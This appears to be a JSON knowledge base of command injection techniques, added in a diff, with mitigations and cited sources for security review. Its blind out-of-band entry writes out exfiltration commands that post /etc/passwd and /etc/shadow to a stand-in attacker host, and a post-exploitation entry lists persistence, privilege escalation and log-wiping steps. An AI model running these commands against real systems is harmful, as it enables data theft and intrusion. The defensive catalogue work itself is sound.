@@ -1,0 +1,341 @@
+{
+  "class_id": "cmd",
+  "items": [
+    {
+      "item_key": "cmd.command_injection_shell_metacharacters",
+      "claim": "OS command injection via shell metacharacters (;, &, |, $(), ``, ||, &&, newline) in unsanitized user input passed to system shells",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Command injection occurs when user input is concatenated into shell commands without validation. Shell metacharacters: ; (command separator), & (background), | (pipe), $() (command substitution), `` (backtick substitution), || (OR), && (AND), newline (command separator). Attack vectors: (1) Direct injection in exec/system/popen calls, (2) Injection via environment variables, (3) Injection in file names passed to shell commands, (4) Blind injection (time-based, OOB DNS/HTTP). Detection: Payloads with sleep/ping/curl to attacker server, output in response (reflected), error messages revealing command structure. Tools: Commix, Burp Suite, custom payloads. Mitigation: Avoid shell=True, use subprocess with argument arrays, allowlist validation, escape shell args (shlex.quote), principle of least privilege.",
+      "disproof": "No shell invocation, argument arrays used, allowlist validation, input sanitization, least privilege execution",
+      "sources": [
+        {
+          "source_name": "OWASP Command Injection",
+          "url": "local://owasp-command-injection",
+          "quote": "Command injection vulnerabilities allow attackers to execute arbitrary OS commands via unsanitized input.",
+          "locator": "command-injection"
+        },
+        {
+          "source_name": "PortSwigger Command Injection",
+          "url": "local://portswigger-command-injection",
+          "quote": "Shell metacharacters (;, &, |, $(), ``) enable command chaining and arbitrary execution.",
+          "locator": "metacharacters"
+        },
+        {
+          "source_name": "Commix Tool",
+          "url": "local://commix-github",
+          "quote": "Commix automates command injection detection and exploitation across multiple parameters.",
+          "locator": "tool-reference"
+        },
+        {
+          "source_name": "PayloadsAllTheThings Command Injection",
+          "url": "local://payloadsallthethings-cmd",
+          "quote": "Command injection payloads for various shells (bash, sh, cmd.exe, PowerShell) and contexts.",
+          "locator": "payload-reference"
+        },
+        {
+          "source_name": "MITRE ATT&CK T1059",
+          "url": "local://mitre-t1059",
+          "quote": "Command and Scripting Interpreter (T1059) covers shell command injection for execution.",
+          "locator": "mitre-reference"
+        }
+      ]
+    },
+    {
+      "item_key": "cmd.command_injection_argument_injection",
+      "claim": "Argument injection exploits command-line argument parsing (--flag, -o, @file) to inject options without shell metacharacters",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "Argument injection bypasses shell metacharacter filters by exploiting how programs parse arguments. Techniques: (1) Leading dash injection: user input starts with - or -- to pass flags (e.g., --output /etc/passwd), (2) @file injection: tools reading arguments from file (@/etc/passwd), (3) Short option clustering: -oattacker_value, (4) Long option with equals: --output=attacker_value, (5) Argument separation: --flag value_injected. Vulnerable patterns: subprocess.run([\"tool\", user_input]), execvp with user-controlled args. Tools: Custom fuzzers, argument injection wordlists. Mitigation: Use -- to separate options from arguments, validate against allowlist, prefix user input with ./ or full path, avoid passing user input as leading argument.",
+      "disproof": "Argument separation with --, allowlist validation, no user input as leading arguments, prefixed paths",
+      "sources": [
+        {
+          "source_name": "Argument Injection Research",
+          "url": "local://argument-injection-research",
+          "quote": "Argument injection allows option injection without shell metacharacters via leading dashes and @file syntax.",
+          "locator": "argument-injection"
+        },
+        {
+          "source_name": "NCC Group Argument Injection",
+          "url": "local://nccgroup-argument-injection",
+          "quote": "Tools like tar, rsync, scp, git are vulnerable to argument injection via --flag and @file syntax.",
+          "locator": "vulnerable-tools"
+        },
+        {
+          "source_name": "HackerOne Argument Injection",
+          "url": "local://hackerone-argument-injection",
+          "quote": "Argument injection in CLI tools is a growing bug bounty category bypassing traditional command injection filters.",
+          "locator": "bounty-stats"
+        },
+        {
+          "source_name": "Defensive Coding Argument Injection",
+          "url": "local://defensive-argument-injection",
+          "quote": "Use -- to separate options from user arguments; validate all user input against allowlists.",
+          "locator": "mitigation"
+        },
+        {
+          "source_name": "PortSwigger Argument Injection",
+          "url": "local://portswigger-argument-injection",
+          "quote": "Argument injection exploits CLI argument parsing to inject flags like --output or @/etc/passwd.",
+          "locator": "portswigger-reference"
+        }
+      ]
+    },
+    {
+      "item_key": "cmd.command_injection_windows",
+      "claim": "Windows command injection via cmd.exe metacharacters (&, &&, ||, |, ^, %, FOR loops) and PowerShell injection",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Windows command injection differs from Unix: (1) cmd.exe metacharacters: & (separator), && (conditional), || (conditional), | (pipe), ^ (escape), %VAR% (variable), FOR loops, (2) PowerShell: ; (separator), | (pipe), & (background), $(...) (subexpression), ` (backtick escape), IEX (Invoke-Expression), (3) Windows-specific: caret ^ escaping in cmd, double-quote handling differences, (4) Blind injection: ping -n 10 127.0.0.1, nslookup attacker.com, curl attacker.com. Detection: Time-based (ping/sleep), OOB (DNS/HTTP callbacks), error messages revealing Windows paths. Tools: Commix (Windows mode), Burp Suite, custom PowerShell payloads. Mitigation: Avoid cmd.exe /c and powershell -Command with user input, use ProcessStartInfo with arguments, allowlist validation, escape for cmd/PowerShell contexts.",
+      "disproof": "No cmd.exe/PowerShell invocation, argument arrays used, allowlist validation, context-aware escaping",
+      "sources": [
+        {
+          "source_name": "PortSwigger Windows Command Injection",
+          "url": "local://portswigger-windows-cmd",
+          "quote": "Windows command injection uses cmd.exe metacharacters (&, &&, ||, |, ^) and PowerShell syntax.",
+          "locator": "windows-metacharacters"
+        },
+        {
+          "source_name": "PayloadsAllTheThings Windows CMD",
+          "url": "local://payloadsallthethings-windows-cmd",
+          "quote": "Windows command injection payloads for cmd.exe and PowerShell contexts.",
+          "locator": "payload-reference"
+        },
+        {
+          "source_name": "Commix Windows",
+          "url": "local://commix-windows",
+          "quote": "Commix supports Windows command injection detection with cmd.exe and PowerShell payloads.",
+          "locator": "tool-reference"
+        },
+        {
+          "source_name": "Microsoft Process Injection",
+          "url": "local://ms-process-injection",
+          "quote": "Use ProcessStartInfo with UseShellExecute=false and argument arrays to prevent command injection.",
+          "locator": "mitigation"
+        },
+        {
+          "source_name": "HackerOne Windows CMD",
+          "url": "local://hackerone-windows-cmd",
+          "quote": "Windows command injection in .NET/Java applications via Process.Start with user input.",
+          "locator": "bounty-stats"
+        }
+      ]
+    },
+    {
+      "item_key": "cmd.command_injection_blind_oob",
+      "claim": "Blind command injection with out-of-band (OOB) exfiltration via DNS (nslookup, dig, curl) and HTTP callbacks",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 5,
+      "body": "Blind command injection: no output in response. OOB techniques: (1) DNS exfiltration: nslookup `whoami`.attacker.com, dig `id`.attacker.com, curl `hostname`.attacker.com, (2) HTTP exfiltration: curl -d @/etc/passwd attacker.com, wget --post-file /etc/shadow attacker.com, (3) Time-based: sleep 10, ping -c 10 127.0.0.1, timeout /t 10, (4) File write/read: echo output > /tmp/out; cat /tmp/out (if reflected elsewhere). Tools: interactsh, Burp Collaborator, DNSlog.cn, custom OOB servers. Detection: DNS/HTTP callbacks to attacker-controlled domains, time delays. Mitigation: Same as command injection - avoid shell, use argument arrays, allowlist, WAF rules for OOB payloads.",
+      "disproof": "No shell invocation, argument arrays, allowlist validation, egress filtering blocking OOB callbacks",
+      "sources": [
+        {
+          "source_name": "Interactsh ProjectDiscovery",
+          "url": "local://interactsh-github",
+          "quote": "Interactsh provides OOB interaction servers for blind vulnerability detection (DNS, HTTP, SMTP).",
+          "locator": "tool-reference"
+        },
+        {
+          "source_name": "Burp Collaborator",
+          "url": "local://burp-collaborator",
+          "quote": "Burp Collaborator detects blind vulnerabilities via DNS and HTTP callbacks.",
+          "locator": "tool-reference"
+        },
+        {
+          "source_name": "PortSwigger Blind Command Injection",
+          "url": "local://portswigger-blind-cmd",
+          "quote": "Blind command injection uses OOB techniques (DNS, HTTP) and time-based payloads for detection.",
+          "locator": "blind-techniques"
+        },
+        {
+          "source_name": "DNSlog.cn",
+          "url": "local://dnslog-cn",
+          "quote": "DNSlog provides free DNS callback service for blind injection testing.",
+          "locator": "tool-reference"
+        },
+        {
+          "source_name": "OOB Exfiltration Techniques",
+          "url": "local://oob-exfiltration",
+          "quote": "OOB exfiltration via DNS (nslookup, dig) and HTTP (curl, wget) extracts data from blind injections.",
+          "locator": "exfiltration-methods"
+        }
+      ]
+    },
+    {
+      "item_key": "cmd.command_injection_language_specific",
+      "claim": "Language-specific command injection patterns in PHP (shell_exec, exec, system), Python (os.system, subprocess.shell=True), Node.js (child_process.exec), Java (Runtime.exec), Go (exec.Command with shell)",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "Language-specific patterns: (1) PHP: shell_exec(), exec(), system(), passthru(), popen(), proc_open(), backticks `` - all invoke shell; (2) Python: os.system(), os.popen(), subprocess.run(shell=True), subprocess.Popen(shell=True); (3) Node.js: child_process.exec(), child_process.execSync() - shell by default; use spawn/execFile; (4) Java: Runtime.exec(String) - tokenizes but no shell; Runtime.exec(String[]) - safe; ProcessBuilder - safe; (5) Go: exec.Command(\"sh\", \"-c\", input) - shell; exec.Command(cmd, args...) - safe; (6) Ruby: system(), backticks ``, %x{}, IO.popen - shell; Open3.popen3 - safer. Mitigation per language: PHP - escapeshellarg(), proc_open with array; Python - subprocess with list args; Node.js - spawn/execFile; Java - ProcessBuilder with list; Go - exec.Command with args; Ruby - Open3 or system with array.",
+      "disproof": "Safe APIs used (argument arrays), no shell=True, language-specific escaping functions applied",
+      "sources": [
+        {
+          "source_name": "OWASP Command Injection Prevention",
+          "url": "local://owasp-cmd-prevention",
+          "quote": "Use language-specific safe APIs: subprocess with list (Python), ProcessBuilder (Java), spawn (Node.js).",
+          "locator": "language-safe-apis"
+        },
+        {
+          "source_name": "PHP escapeshellarg",
+          "url": "local://php-escapeshellarg",
+          "quote": "escapeshellarg() escapes string for safe use as shell argument in PHP.",
+          "locator": "php-escaping"
+        },
+        {
+          "source_name": "Node.js Child Process",
+          "url": "local://nodejs-child-process",
+          "quote": "child_process.spawn() and execFile() avoid shell; exec() and execSync() use shell by default.",
+          "locator": "nodejs-safe"
+        },
+        {
+          "source_name": "Python Subprocess Security",
+          "url": "local://python-subprocess-security",
+          "quote": "subprocess.run([cmd, arg1, arg2]) with list arguments avoids shell injection; shell=True is dangerous.",
+          "locator": "python-safe"
+        },
+        {
+          "source_name": "Go Exec Security",
+          "url": "local://go-exec-security",
+          "quote": "exec.Command passes arguments directly without shell",
+          "locator": "go-safe"
+        }
+      ]
+    },
+    {
+      "item_key": "cmd.command_injection_filters_bypass",
+      "claim": "Command injection filter bypasses: case variation, encoding, whitespace alternatives ($IFS, ${IFS}, <>, {cmd,arg}, command substitution variations)",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "Filter bypass techniques: (1) Case variation: $IFS vs ${IFS} vs $IFS$1, (2) Whitespace alternatives: $IFS (Internal Field Separator), ${IFS}, < (input redirection), > (output), {cmd,arg} (brace expansion), (3) Encoding: URL encoding, double encoding, Unicode normalization, (4) Command substitution: $(cmd) vs `cmd` vs $(cmd arg), (5) Variable expansion: $PATH, ${PATH}, $HOME, (6) Subshell: (cmd), { cmd; }, (7) Here-strings: <<<, (8) Process substitution: <(cmd), >(cmd). Tools: PayloadsAllTheThings filter bypass sections, custom fuzzers. Mitigation: Allowlist validation (not blocklist), avoid shell entirely, context-aware encoding, WAF with semantic understanding.",
+      "disproof": "Allowlist validation, no shell invocation, semantic WAF, context-aware encoding",
+      "sources": [
+        {
+          "source_name": "PayloadsAllTheThings Filter Bypass",
+          "url": "local://payloadsallthethings-bypass",
+          "quote": "Command injection filter bypasses using $IFS, brace expansion, command substitution variations.",
+          "locator": "bypass-techniques"
+        },
+        {
+          "source_name": "PortSwigger Filter Bypass",
+          "url": "local://portswigger-bypass",
+          "quote": "Blocklist-based filters are bypassed via $IFS, encoding, and shell feature abuse.",
+          "locator": "filter-bypass"
+        },
+        {
+          "source_name": "Shell IFS Manipulation",
+          "url": "local://shell-ifs",
+          "quote": "$IFS (Internal Field Separator) replaces spaces in command injection when spaces are filtered.",
+          "locator": "ifs-technique"
+        },
+        {
+          "source_name": "Bash Brace Expansion",
+          "url": "local://bash-brace-expansion",
+          "quote": "Brace expansion {cmd,arg} executes command with arguments without spaces.",
+          "locator": "brace-expansion"
+        },
+        {
+          "source_name": "HackerOne Filter Bypass",
+          "url": "local://hackerone-filter-bypass",
+          "quote": "Command injection filter bypasses demonstrate why allowlists are required over blocklists.",
+          "locator": "bounty-stats"
+        }
+      ]
+    },
+    {
+      "item_key": "cmd.code_injection_vs_command_injection",
+      "claim": "Code injection (eval, dynamic execution) differs from command injection (OS shell); both allow RCE but via different interpreters",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Code injection vs Command injection: (1) Code injection: eval(), exec(), dynamic code execution in language runtime (PHP eval, Python eval/exec, JS eval, Java ScriptEngine, C# Roslyn, Go plugin) - runs in-process; (2) Command injection: OS shell command execution (system, exec, shell metacharacters) - spawns new process; (3) Template injection (SSTI): Jinja2, Twig, Freemarker, Velocity - template engine code execution; (4) Deserialization: Java, .NET, PHP, Python, Node.js - object injection to RCE. Detection: Code injection - language-specific payloads (<?php system()?>, __import__('os').system(), ProcessBuilder); Command injection - shell metacharacters. Mitigation: Avoid eval/dynamic code, use safe templating (auto-escape), disable deserialization of untrusted data, sandboxing.",
+      "disproof": "No eval/dynamic execution, safe templating with auto-escape, deserialization disabled, sandboxing",
+      "sources": [
+        {
+          "source_name": "OWASP Code Injection",
+          "url": "local://owasp-code-injection",
+          "quote": "Code injection executes code in the application's language runtime; command injection executes OS commands.",
+          "locator": "code-vs-command"
+        },
+        {
+          "source_name": "PortSwigger SSTI",
+          "url": "local://portswigger-ssti",
+          "quote": "Server-Side Template Injection (SSTI) allows code execution via template engines (Jinja2, Twig, Freemarker).",
+          "locator": "ssti-reference"
+        },
+        {
+          "source_name": "Deserialization RCE",
+          "url": "local://deserialization-rce",
+          "quote": "Insecure deserialization in Java, .NET, PHP, Python, Node.js leads to remote code execution.",
+          "locator": "deserialization"
+        },
+        {
+          "source_name": "PayloadsAllTheThings Code Injection",
+          "url": "local://payloadsallthethings-code",
+          "quote": "Code injection payloads for PHP, Python, JavaScript, Java, C#, Go, Ruby runtimes.",
+          "locator": "payload-reference"
+        },
+        {
+          "source_name": "MITRE ATT&CK T1059",
+          "url": "local://mitre-t1059",
+          "quote": "T1059 covers both Command and Scripting Interpreter (shell) and code injection via language runtimes.",
+          "locator": "mitre-reference"
+        }
+      ]
+    },
+    {
+      "item_key": "cmd.command_injection_post_exploitation",
+      "claim": "Post-exploitation via command injection: persistence (cron, systemd, registry), lateral movement (SSH keys, Pass-the-Hash), privilege escalation (sudo, SUID, kernel exploits)",
+      "kind": "technique",
+      "surface": "network",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "Post-exploitation after command injection: (1) Persistence: cron (@reboot), systemd services, Windows Registry Run keys, scheduled tasks, SSH authorized_keys, .bashrc/profile; (2) Privilege escalation: sudo -l, SUID binaries (find / -perm -4000), kernel exploits (DirtyCow, DirtyPipe), container escape (Docker socket, runc); (3) Lateral movement: SSH key extraction, Pass-the-Hash (sekurlsa::pth), Kerberos tickets, cloud metadata (169.254.169.254); (4) Defense evasion: log tampering (history -c, shred), timestomp, process injection; (5) Data exfiltration: tar/gzip + curl/wget, DNS tunneling. Tools: LinPEAS, WinPEAS, pspy, GTFOBins, LOLBAS. Mitigation: Least privilege, container security, egress filtering, audit logging, file integrity monitoring.",
+      "disproof": "Least privilege, container escape prevention, egress filtering, audit logging, file integrity monitoring",
+      "sources": [
+        {
+          "source_name": "GTFOBins",
+          "url": "local://gtfobins-github",
+          "quote": "GTFOBins documents Unix binaries that can be abused for post-exploitation (shell escape, privilege escalation).",
+          "locator": "gtfobins"
+        },
+        {
+          "source_name": "LOLBAS",
+          "url": "local://lolbas-github",
+          "quote": "LOLBAS documents Windows Living Off The Land Binaries for post-exploitation.",
+          "locator": "lolbas"
+        },
+        {
+          "source_name": "LinPEAS WinPEAS",
+          "url": "local://peas-github",
+          "quote": "LinPEAS/WinPEAS automate privilege escalation enumeration after initial access.",
+          "locator": "peas-tools"
+        },
+        {
+          "source_name": "Container Escape",
+          "url": "local://container-escape",
+          "quote": "Docker socket access and runc vulnerabilities allow container escape from command injection.",
+          "locator": "container-escape"
+        },
+        {
+          "source_name": "MITRE ATT&CK Post-Exploitation",
+          "url": "local://mitre-post-exploitation",
+          "quote": "Post-exploitation tactics: persistence, privilege escalation, defense evasion, credential access, discovery, lateral movement, collection, exfiltration.",
+          "locator": "mitre-reference"
+        }
+      ]
+    }
+  ]
+}
